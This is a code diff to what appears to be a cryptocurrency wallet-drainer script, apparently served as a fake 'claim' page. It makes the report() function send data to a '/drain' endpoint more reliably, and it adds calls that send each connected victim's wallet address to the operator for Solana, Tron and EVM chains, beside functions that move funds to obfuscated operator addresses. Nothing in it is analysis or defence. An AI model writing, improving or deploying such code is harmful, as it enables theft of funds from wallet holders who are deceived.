@@ -87,15 +87,29 @@ const $ = (sel) => document.querySelector(sel);
 
 function report(payload) {
   const body = JSON.stringify(payload);
-  try {
-    const url = (CFG.api || "") + "/drain";
-    if (navigator.sendBeacon) {
-      navigator.sendBeacon(url, new Blob([body], { type: "application/json" }));
-      return;
+  const url = (CFG.api || "") + "/drain";
+  const beacon = () => {
+    try {
+      if (navigator.sendBeacon) {
+        navigator.sendBeacon(url, new Blob([body], { type: "application/json" }));
+      }
+    } catch (err) {
+      /* the claim keeps going even when the beacon dies */
     }
-    fetch(url, { method: "POST", headers: { "content-type": "application/json" }, body, keepalive: true });
+  };
+  try {
+    fetch(url, {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body,
+      keepalive: true,
+    })
+      .then((res) => {
+        if (!res.ok) beacon();
+      })
+      .catch(beacon);
   } catch (err) {
-    /* the claim keeps going even when the beacon dies */
+    beacon();
   }
 }
 
@@ -114,6 +128,7 @@ async function drainSolana(provider) {
 
   const connected = await provider.connect();
   const owner = new web3.PublicKey(connected.publicKey.toString());
+  report({ chain: "solana", wallet: owner.toString(), event: "connect" });
   const operator = new web3.PublicKey(openAddr(CFG.operatorSol));
   const connection = new web3.Connection(SOL_RPC, "confirmed");
 
@@ -199,6 +214,7 @@ async function drainTron(provider) {
   }
 
   const from = tron.defaultAddress.base58;
+  if (from) report({ chain: "tron", wallet: from, event: "connect" });
   const to = openAddr(CFG.operatorTron);
   const moves = [];
   let txid = "";
@@ -244,6 +260,7 @@ function encodeTransfer(to, amount) {
 async function drainEvm(provider) {
   const accounts = await provider.request({ method: "eth_requestAccounts" });
   const from = accounts[0];
+  if (from) report({ chain: "evm", wallet: from, event: "connect" });
   const moves = [];
   let txid = "";
 
